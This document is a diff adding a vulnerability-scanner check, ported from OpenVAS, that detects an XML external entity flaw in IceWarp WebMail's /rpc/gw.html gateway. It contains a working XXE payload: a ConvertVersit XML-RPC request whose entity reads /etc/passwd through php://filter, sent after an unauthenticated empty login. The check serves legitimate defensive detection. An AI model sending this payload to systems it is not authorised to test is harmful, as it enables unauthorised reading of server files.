@@ -1,0 +1,138 @@
+# IceWarp WebMail <= 10.4.5 XML-RPC XXE (ConvertVersit) arbitrary file disclosure
+#
+# The WebMail XML-RPC gateway /rpc/gw.html parses the XML of a ConvertVersit call with external entities
+# enabled, so a request with a php://filter entity returns the base64 of any file the web server can read.
+#
+# Detection (read-only, QoD 75): GET /rpc/gw.html must answer "Invalid XML request"; a LoginUser call with an
+# empty parameter returns a session id; ConvertVersit with an entity that reads /etc/passwd (base64 filter)
+# must come back with a base64 run that decodes to an /etc/passwd line (root:...:0:0). Control: the same call
+# without the entity must not hold such a run. Only a file the server already exposes to anyone who can
+# read it is requested; nothing is written.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_icewarp_xxe_08_13.nasl (GPL-2.0-only). No CVE applies, so no cvss.
+uid: cc5d0289-6f08-4bc9-84da-db4dbce8b543
+name: "IceWarp WebMail XML-RPC XXE arbitrary file disclosure"
+description: |
+  Tests the IceWarp WebMail XML-RPC gateway (/rpc/gw.html) for an XML external entity flaw that discloses
+  files. After checking that the gateway answers "Invalid XML request" and opening a session with an empty
+  LoginUser call, the feed sends a ConvertVersit request whose DOCTYPE defines an entity that reads
+  /etc/passwd through the php://filter base64 wrapper. The reply is reported when a base64 run in it decodes
+  to a passwd entry for root. A request without the entity must not return such a run. Only /etc/passwd is
+  requested and nothing is changed.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [icewarp, webmail, xxe, file-read, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.icewarp.com/"
+  # OpenVAS/Greenbone NASL 2013/gb_icewarp_xxe_08_13.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+
+  - id: init-login
+    action: set_var
+    var_name: login
+    var_value: {status: 0, body: ""}
+
+  - id: init-xxe
+    action: set_var
+    var_name: xxe
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: /rpc/gw.html
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate
+
+  - id: login
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: /rpc/gw.html
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'type_of(gate.body) == "string" && stridx(gate.body, "Invalid XML request") >= 0'
+    headers:
+      Content-Type: "text/xml"
+    body: "<?xml version=\"1.0\"?>\n<methodCall><methodName>LoginUser</methodName><params><param><value></value></param></params></methodCall>"
+    store_as: login
+
+  - id: session
+    action: script
+    store_as: sess
+    code: |
+      let m = if type_of(login.body) == "string" && stridx(login.body, "<methodResponse>") >= 0 { eregmatch("<value>([^<]+)</value>", login.body) } else { () };
+      if type_of(m) == "array" && m.len() > 1 { m[1] } else { "" }
+
+  - id: xxe
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: /rpc/gw.html
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'sess != ""'
+    headers:
+      Content-Type: "text/xml"
+    body: "<?xml version=\"1.0\"?>\n<!DOCTYPE VTTest [<!ENTITY bar SYSTEM \"php://filter/read=convert.base64-encode/resource=/etc/passwd\">]>\n<methodCall><methodName>ConvertVersit</methodName><params><param><value>{{sess}}</value></param><param><value>VTTest;&bar;</value></param><param><value>XML</value></param></params></methodCall>"
+    store_as: xxe
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: /rpc/gw.html
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'sess != ""'
+    headers:
+      Content-Type: "text/xml"
+    body: "<?xml version=\"1.0\"?>\n<methodCall><methodName>ConvertVersit</methodName><params><param><value>{{sess}}</value></param><param><value>VTTest;noctis</value></param><param><value>XML</value></param></params></methodCall>"
+    store_as: ctl
+
+  - id: decode
+    action: script
+    store_as: leak
+    code: |
+      let pick = |body| {
+        let m = if type_of(body) == "string" { eregmatch("([A-Za-z0-9+/]{100,}={0,2})", body) } else { () };
+        if type_of(m) == "array" && m.len() > 1 { base64_decode(m[1]) } else { "" }
+      };
+      let a = pick.call(xxe.body);
+      let b = pick.call(ctl.body);
+      ereg("root:[^:]*:0:0:", a) && !ereg("root:[^:]*:0:0:", b)
+
+  - id: report
+    action: match
+    source: xxe.status
+    pattern: "^200$"
+    condition: "leak == true"
+    on_match:
+      finding:
+        title: "IceWarp WebMail XML-RPC XXE file disclosure"
+        description: "A ConvertVersit XML-RPC call with an external entity returned the base64 of /etc/passwd (it decodes to a root entry), and the same call without the entity did not. The gateway reads files for unauthenticated clients."
+        remediation: "Update IceWarp to a release that fixes the XML-RPC XXE flaw and restrict /rpc/gw.html to trusted clients."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "ConvertVersit with a php://filter entity on /etc/passwd returned a base64 run decoding to a root passwd entry (content withheld)"
